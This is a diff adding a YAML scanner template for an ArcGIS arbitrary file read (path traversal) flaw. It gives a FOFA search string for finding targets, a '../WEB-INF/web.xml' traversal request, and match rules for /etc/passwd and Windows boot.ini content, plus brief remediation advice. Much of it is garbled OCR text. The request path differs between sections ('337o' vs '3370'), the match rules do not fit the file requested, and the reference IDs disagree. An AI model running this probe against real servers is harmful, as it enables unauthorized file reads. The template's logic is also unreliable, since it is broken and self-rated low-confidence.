@@ -1,0 +1,126 @@
+Id:
+VulnIde: 'vuln-Tss-20749'
+Name: 'ArcGIS 地理信息系统 任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/arcgis/manager/337o/js/../WEB-INF/web.xml'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: 'OCR 语料请求（图片识别，可能有误差）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 40
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ArcGIS 地理信息系统 任意文件读取漏洞
+  【文章摘要】Fofa语法app=&quot;esri-ArcGIS&quot;漏洞POCGET /arcgis/manager/3370/js/../WEB-INF/web.xml HTTP/1.0响应代码特征200响应内容特征
+  【文章关键词】ArcGIS 地理信息系统 任意文件读取漏洞
+  
+  【复现要点（OCR 语料节选，联合文章上下文判读）】
+  --- img 1743652739133722.png ---
+  Request
+  数据包扫描
+  美化
+  热加载
+  构造请求
+  Responses2644bytes/9ms
+  美化
+  编码
+  请输入定位响应
+  GET-/arcgis/manager/337o/js/../WEB-INF/web.xml-HTTP/1.0
+  HTTP/1.1·200-0K
+  Accept-Ranges:-bytes
+  Host
+  E
+  User-Agent:-Mozi11a/5.0-(Windows-NT-10.0;-Win64;x64)-App1eWebKit/537.36-(KHTML,-1ike-Gecko)-Chrome/
+  ETag:-W/"2644-1371717688000"
+  Accept:·text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;
+  113.0.5672.127-Safari/537.36
+  Last-Modified:-Thu,·20-Jun-2013-08:41:28-GMT
+  Content-Type: application/xml
+  q=0.8,application/signed-exchange;v-b3;q-0.7
+  Date:Mon, -04-Nov-2024-02:55:43-GMT
+  Accept-Encoding: gzip,deflate
+  Connection:-close
+  
+  【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+  【语料来源】xsssql 图片 OCR（xsssql/aid-42530）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=142530
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ArcGIS 地理信息系统 任意文件读取漏洞
+    Description: |
+      【语料描述】ArcGIS 地理信息系统 任意文件读取漏洞
+      【文章摘要】Fofa语法app=&quot;esri-ArcGIS&quot;漏洞POCGET /arcgis/manager/3370/js/../WEB-INF/web.xml HTTP/1.0响应代码特征200响应内容特征
+      【文章关键词】ArcGIS 地理信息系统 任意文件读取漏洞
+      
+      【复现要点（OCR 语料节选，联合文章上下文判读）】
+      --- img 1743652739133722.png ---
+      Request
+      数据包扫描
+      美化
+      热加载
+      构造请求
+      Responses2644bytes/9ms
+      美化
+      编码
+      请输入定位响应
+      GET-/arcgis/manager/337o/js/../WEB-INF/web.xml-HTTP/1.0
+      HTTP/1.1·200-0K
+      Accept-Ranges:-bytes
+      Host
+      E
+      User-Agent:-Mozi11a/5.0-(Windows-NT-10.0;-Win64;x64)-App1eWebKit/537.36-(KHTML,-1ike-Gecko)-Chrome/
+      ETag:-W/"2644-1371717688000"
+      Accept:·text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;
+      113.0.5672.127-Safari/537.36
+      Last-Modified:-Thu,·20-Jun-2013-08:41:28-GMT
+      Content-Type: application/xml
+      q=0.8,application/signed-exchange;v-b3;q-0.7
+      Date:Mon, -04-Nov-2024-02:55:43-GMT
+      Accept-Encoding: gzip,deflate
+      Connection:-close
+      
+      【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+      【语料来源】xsssql 图片 OCR（xsssql/aid-42530）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-42530, OCR)
+    Description: |
+      [Corpus-OCR] Arbitrary File Read / Path Traversal (xsssql aid-42530). Probe request and match features are recovered via OCR from corpus screenshots; OCR errors are possible, treat results as low-confidence.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
